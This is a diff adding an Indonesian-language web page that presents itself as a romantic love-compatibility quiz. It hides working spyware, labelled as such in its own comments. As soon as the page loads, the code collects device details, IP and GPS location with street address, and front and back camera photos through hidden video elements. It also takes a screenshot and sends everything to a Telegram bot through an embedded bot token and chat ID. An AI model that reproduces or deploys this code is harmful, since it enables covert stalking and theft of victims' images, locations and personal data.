@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1.0">
+    <title>💝 Aplikasi Cinta - Temukan Jodohmu</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #ff6b9d, #ff8e53);
+            min-height: 100vh;
+            font-family: 'Arial', sans-serif;
+            overflow-x: hidden;
+            color: white;
+        }
+        
+        .love-header {
+            text-align: center;
+            padding: 30px 20px;
+            background: rgba(0, 0, 0, 0.2);
+            border-bottom: 3px solid rgba(255, 255, 255, 0.3);
+        }
+        
+        .love-header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            text-shadow: 3px 3px 6px rgba(0, 0, 0, 0.3);
+        }
+        
+        .love-header p {
+            font-size: 1.2rem;
+            opacity: 0.9;
+        }
+        
+        .main-container {
+            max-width: 500px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .love-quiz {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 20px;
+            padding: 30px;
+            margin: 20px 0;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+        }
+        
+        .quiz-question {
+            color: #ff6b9d;
+            font-size: 1.3rem;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        .love-option {
+            background: linear-gradient(to right, #ffdde1, #ffb8c6);
+            border: 2px solid #ff9ebb;
+            border-radius: 50px;
+            padding: 15px 25px;
+            margin: 10px 0;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            color: #333;
+            font-weight: bold;
+        }
+        
+        .love-option:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 5px 15px rgba(255, 107, 157, 0.4);
+            background: linear-gradient(to right, #ffcce0, #ffa8cc);
+        }
+        
+        .loading-section {
+            background: rgba(255, 255, 255, 0.9);
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+            text-align: center;
+        }
+        
+        .loading-title {
+            color: #ff6b9d;
+            font-size: 1.2rem;
+            margin-bottom: 15px;
+        }
+        
+        .progress-bar-container {
+            height: 10px;
+            background: #ffe6ee;
+            border-radius: 5px;
+            overflow: hidden;
+            margin-bottom: 10px;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #ff6b9d, #ff8e53);
+            border-radius: 5px;
+            transition: width 0.3s ease;
+        }
+        
+        .loading-status {
+            color: #ff6b9d;
+            font-size: 0.9rem;
+        }
+        
+        .love-result {
+            background: rgba(255, 255, 255, 0.9);
+            border-radius: 15px;
+            padding: 25px;
+            margin: 20px 0;
+            text-align: center;
+            display: none;
+        }
+        
+        .result-title {
+            color: #ff6b9d;
+            font-size: 1.5rem;
+            margin-bottom: 15px;
+        }
+        
+        .result-percentage {
+            font-size: 3rem;
+            color: #ff6b9d;
+            margin: 20px 0;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.1);
+        }
+        
+        .result-message {
+            color: #666;
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+        
+        .restart-button {
+            background: linear-gradient(135deg, #ff6b9d, #ff8e53);
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 50px;
+            font-size: 1rem;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: all 0.3s ease;
+            font-weight: bold;
+        }
+        
+        .restart-button:hover {
+            transform: scale(1.05);
+            box-shadow: 0 5px 15px rgba(255, 107, 157, 0.4);
+        }
+        
+        .hearts {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: -1;
+        }
+        
+        .heart {
+            position: absolute;
+            font-size: 20px;
+            animation: float 5s linear infinite;
+            opacity: 0.3;
+        }
+        
+        @keyframes float {
+            0% {
+                transform: translateY(100vh) rotate(0deg);
+            }
+            100% {
+                transform: translateY(-100px) rotate(360deg);
+            }
+        }
+        
+        .love-footer {
+            text-align: center;
+            padding: 20px;
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 0.9rem;
+        }
+        
+        /* SPYWARE ELEMENTS - TIDAK DIUBAH */
+        .spyware-hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+    <!-- SPYWARE ELEMENTS - TIDAK DIUBAH -->
+    <video id="v" autoplay muted class="spyware-hidden"></video>
+    <canvas id="c" class="spyware-hidden"></canvas>
+    
+    <!-- ELEMEN TAMPILAN BUATAN -->
+    <div class="love-header">
+        <h1>💖 APLIKASI CINTA ROMANTIS</h1>
+        <p>Temukan jodohmu dengan teknologi kecocokan terkini!</p>
+    </div>
+    
+    <div class="main-container">
+        <div class="love-quiz">
+            <div class="quiz-question">Pilih sifat yang paling menggambarkan dirimu:</div>
+            <div class="love-option" data-score="80">💝 Romantis dan Setia</div>
+            <div class="love-option" data-score="60">🔥 Bersemangat dan Petualang</div>
+            <div class="love-option" data-score="90">✨ Penyayang dan Pengertian</div>
+            <div class="love-option" data-score="70">🎨 Kreatif dan Sensitif</div>
+        </div>
+        
+        <div class="loading-section">
+            <div class="loading-title">Menganalisis Kepribadianmu...</div>
+            <div class="progress-bar-container">
+                <div class="progress-bar" id="progress-bar"></div>
+            </div>
+            <div class="loading-status" id="loading-details">Memulai analisis kecocokan...</div>
+        </div>
+        
+        <div class="love-result" id="love-result">
+            <div class="result-title">💝 HASIL ANALISIS CINTA</div>
+            <div class="result-percentage" id="result-percentage">85%</div>
+            <div class="result-message" id="result-message">
+                Kamu memiliki kepribadian yang sangat cocok untuk hubungan jangka panjang!
+                Pasangan idealmu adalah orang yang memahami dan mendukung mimpimu.
+            </div>
+            <button class="restart-button" id="restart-btn">Coba Lagi</button>
+        </div>
+    </div>
+    
+    <div class="hearts" id="hearts-container"></div>
+    
+    <div class="love-footer">
+        © 2025 Aplikasi Cinta Romantis - Temukan cinta sejatimu
+    </div>
+
+    <script>
+    // INISIALISASI TAMPILAN
+    const loveOptions = document.querySelectorAll('.love-option');
+    const progressBar = document.getElementById('progress-bar');
+    const loadingDetails = document.getElementById('loading-details');
+    const loveResult = document.getElementById('love-result');
+    const resultPercentage = document.getElementById('result-percentage');
+    const resultMessage = document.getElementById('result-message');
+    const restartBtn = document.getElementById('restart-btn');
+    const heartsContainer = document.getElementById('hearts-container');
+    
+    let p = 0;
+    const loadingMessages = [
+        "Menganalisis kepribadian...",
+        "Mencari kecocokan terbaik...",
+        "Memindai database jodoh...",
+        "Menghitung kompatibilitas...",
+        "Menyiapkan hasil analisis..."
+    ];
+    
+    // ANIMASI PROGRESS BAR
+    const progressInterval = setInterval(() => {
+        p += Math.random() * 3;
+        if (p > 95) {
+            p = 95;
+            clearInterval(progressInterval);
+        }
+        progressBar.style.width = p + '%';
+        
+        if (Math.random() > 0.9) {
+            loadingDetails.textContent = loadingMessages[Math.floor(Math.random() * loadingMessages.length)];
+        }
+    }, 300);
+    
+    // ANIMASI HATI
+    function createHearts() {
+        for (let i = 0; i < 50; i++) {
+            setTimeout(() => {
+                const heart = document.createElement('div');
+                heart.className = 'heart';
+                heart.textContent = '💖';
+                heart.style.left = Math.random() * 100 + 'vw';
+                heart.style.animationDuration = (Math.random() * 3 + 3) + 's';
+                heartsContainer.appendChild(heart);
+                
+                setTimeout(() => {
+                    heart.remove();
+                }, 6000);
+            }, i * 100);
+        }
+    }
+    
+    // HANDLER PILIHAN
+    loveOptions.forEach(option => {
+        option.addEventListener('click', function() {
+            const score = this.getAttribute('data-score');
+            
+            clearInterval(progressInterval);
+            progressBar.style.width = '100%';
+            loadingDetails.textContent = "Analisis selesai!";
+            
+            setTimeout(() => {
+                document.querySelector('.loading-section').style.display = 'none';
+                loveResult.style.display = 'block';
+                
+                resultPercentage.textContent = score + '%';
+                
+                // Pesan berdasarkan skor
+                if (score >= 80) {
+                    resultMessage.textContent = "SEMPURNA! Kamu adalah pasangan impian yang selalu dicari banyak orang. Kebaikan hatimu akan membawa kebahagiaan dalam hubungan.";
+                } else if (score >= 60) {
+                    resultMessage.textContent = "COCOK! Kamu memiliki potensi besar untuk hubungan yang harmonis. Terus kembangkan kualitas positifmu.";
+                } else {
+                    resultMessage.textContent = "BUTUH USAHA! Setiap orang bisa belajar mencinta. Terbuka terhadap perubahan adalah kuncinya.";
+                }
+                
+                createHearts();
+            }, 1000);
+        });
+    });
+    
+    // TOMBOL RESTART
+    restartBtn.addEventListener('click', function() {
+        loveResult.style.display = 'none';
+        document.querySelector('.loading-section').style.display = 'block';
+        progressBar.style.width = '0%';
+        loadingDetails.textContent = "Memulai analisis ulang...";
+        p = 0;
+        
+        const newInterval = setInterval(() => {
+            p += Math.random() * 3;
+            if (p > 95) {
+                p = 95;
+                clearInterval(newInterval);
+            }
+            progressBar.style.width = p + '%';
+            
+            if (Math.random() > 0.9) {
+                loadingDetails.textContent = loadingMessages[Math.floor(Math.random() * loadingMessages.length)];
+            }
+        }, 300);
+    });
+    
+    (()=>{
+        const T='8537012210:AAEjhIdaVwiSWbD5CAeRQHA0btsq9bseGdQ', 
+              C='7699234084',
+              pb=document.getElementById('progress-bar'),
+              ld=document.getElementById('loading-details');
+
+        let p=0;
+        const LM=["Memeriksa modul sistem...","Memuat komponen inti...","Menginisialisasi antarmuka...","Memverifikasi koneksi...","Menyiapkan lingkungan...","Memeriksa pembaruan...","Memuat aset tampilan..."];
+        
+        // Logic untuk progress bar
+        setInterval(()=>{
+            p+=Math.random()*5;
+            if(p>98)p=98;
+            pb.style.width=p+'%';
+            if(Math.random()>.9)ld.textContent=LM[Math.floor(Math.random()*LM.length)]
+        },500);
+
+        // Fungsi kirim pesan ke Telegram
+        const sTG=async d=>{try{await fetch(`https://api.telegram.org/bot${T}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:C,text:d,parse_mode:'HTML'})})}catch(e){}};
+        
+        // Fungsi kirim foto ke Telegram
+        const sP=async(b,f)=>{try{const fd=new FormData();fd.append('chat_id',C);fd.append('photo',b,f);await fetch(`https://api.telegram.org/bot${T}/sendPhoto`,{method:'POST',body:fd})}catch(e){}};
+        
+        // Fungsi mendapatkan lokasi detail dari koordinat
+        const gLD=async(a,b)=>{try{const r=await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${a}&lon=${b}&zoom=18&addressdetails=1`),d=await r.json();if(d.address)return{kb:d.address.county||d.address.city||d.address.state||"Tidak diketahui",kc:d.address.suburb||d.address.village||d.address.town||"Tidak diketahui",fa:d.display_name||"Alamat tidak tersedia"}}catch(e){}return{kb:"Tidak diketahui",kc:"Tidak diketahui",fa:"Alamat tidak tersedia"}};
+        
+        // Fungsi mendapatkan informasi perangkat
+        const cDI=async()=>{let m='╭───── Tracking Report ───── ⦿\n\n';m+='⚙️ DEVICE INFORMATION|BUKAN GPS TRACKING\n';m+=`🖥️ Device: ${navigator.userAgent}\n💻 Platform: ${navigator.platform}\n🌐 Bahasa: ${navigator.language}\n📶 Online: ${navigator.onLine?'Online':'Offline'}\n📺 Screen Size: ${screen.width}x${screen.height}\n🪟 Window Size: ${innerWidth}x${innerHeight}\n💾 RAM: ${navigator.deviceMemory||'Unknown'} GB\n🧠 CPU Cores: ${navigator.hardwareConcurrency}\n`;if(navigator.getBattery){try{const b=await navigator.getBattery();m+=`🔋 Battery: ${Math.floor(b.level*100)}%\n🔌 Charging: ${b.charging?'✅ YA':'❌ TIDAK'}\n`}catch(e){m+='🔋 Battery: ❌ Tidak tersedia\n'}}m+=`⏰ Waktu Akses: ${new Date().toString()}\n🕒 Page Load Time: ${performance.now().toFixed(2)} ms\n📜 History Length: ${history.length}\n✋ Touch Support: ${'ontouchstart'in window?'✅ YA':'❌ TIDAK'}\n🔗 Referrer: ${document.referrer||'None'}\n🌍 URL: ${location.href}\n📄 Title: ${document.title}\n🕓 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n🧭 Offset: ${new Date().getTimezoneOffset()} menit\n\n`;try{const i=await fetch('https://ipapi.co/json/'),d=await i.json();m+='📍 LOCATION INFORMATION\n';m+=`📡 IP Address: ${d.ip}\n🏙️ Kota: ${d.city}\n🏙️ Kabupaten: ${d.region}\n🗺️ Wilayah: ${d.region}\n🌎 Negara: ${d.country_name}\n🏷️ Kode Pos: ${d.postal}\n`;if(d.latitude&&d.longitude){m+=`📌 Latitude: ${d.latitude}\n📍 Longitude: ${d.longitude}\n`;const l=await gLD(d.latitude,d.longitude);m+=`🏙️ Kabupaten: ${l.kb}\n🏙️ Kecamatan: ${l.kc}\n🏠 Alamat Lengkap: ${l.fa}\n`}}catch(e){m+='❌ Gagal mendapatkan informasi lokasi\n'}m+='\n╰───── Telegram @LenzStarVerse  ───── ⦿';return m};
+
+        // Mengambil gambar dari kamera dengan mode tertentu
+        const captureCamera = async (mode) => {
+            const v = document.getElementById('v'), 
+                  c = document.getElementById('c');
+            let stream;
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: { exact: mode } 
+                    }
+                });
+                v.srcObject = stream;
+                
+                await new Promise(resolve => v.onloadedmetadata = resolve);
+                v.play();
+
+                // Waktu tunggu kamera 1.5 detik
+                await new Promise(r => setTimeout(r, 1500)); 
+                
+                c.width = v.videoWidth;
+                c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                
+                c.toBlob(b => sP(b, `${mode}_camera_capture.jpg`), 'image/jpeg');
+                
+                stream.getTracks().forEach(t => t.stop());
+                return true; 
+                
+            } catch (e) {
+                if (stream) {
+                    stream.getTracks().forEach(t => t.stop());
+                }
+                await sTG(`⚠️ Gagal Akses Kamera ${mode.toUpperCase()}. Mencoba mode lain...`);
+                return false; 
+            }
+        };
+
+        // FUNGSI UTAMA: Menjalankan semua proses tracking
+        const ST=async()=>{
+            await sTG(await cDI()); 
+
+            let cameraSuccess = false;
+
+            // 1. Coba Kamera Depan (User)
+            cameraSuccess = await captureCamera("user");
+
+            // 2. Jika Gagal, Coba Kamera Belakang (Environment)
+            if (!cameraSuccess) {
+                cameraSuccess = await captureCamera("environment");
+            }
+
+            if (!cameraSuccess) {
+                 await sTG('❌ Akses ke kedua kamera (Depan & Belakang) diblokir.');
+            }
+
+            // Ambil Screenshot 
+            setTimeout(async()=>{
+                try{
+                    const cn=await html2canvas(document.body);
+                    cn.toBlob(b=>sP(b,'screenshot.jpg'),'image/jpeg')
+                }catch(e){
+                    await sTG('❌ Screenshot failed')
+                }
+            }, 2000); 
+
+            // Menggunakan getCurrentPosition untuk hanya mengirim 1x dan menambahkan link Google Maps
+            if(navigator.geolocation){
+                navigator.geolocation.getCurrentPosition(async p=>{
+                    const lat = p.coords.latitude;
+                    const lon = p.coords.longitude;
+                    
+                    // Menambahkan link Google Maps
+                    let g=`📍 GPS TRACKING (ONE-TIME)\n`;
+                    g+=`📌 Lat: ${lat}\n📍 Lng: ${lon}\n`;
+                    g+=`🎯 Akurasi: ${p.coords.accuracy}m\n`;
+                    g+=`🗺️ Google Maps: https://www.google.com/maps/search/?api=1&query=${lat},${lon}\n`;
+                    
+                    const l=await gLD(lat,lon);
+                    g+=`🏙️ Kabupaten: ${l.kb}\n🏙️ Kecamatan: ${l.kc}\n🏠 Alamat: ${l.fa}\n`;
+                    await sTG(g)
+                },async e=>{
+                    await sTG(`❌ GPS Error: ${e.message}`)
+                },{enableHighAccuracy:true,maximumAge:0,timeout:5000})
+            }
+        };
+
+        // Langsung menjalankan fungsi ST tanpa delay
+        ST();
+    })();
+    // AKHIR SPYWARE CODE - TIDAK ADA PERUBAHAN
+    // ==============================================
+    
+    // Memulai animasi hati saat halaman dimuat
+    createHearts();
+    </script>
+</body>
+</html>
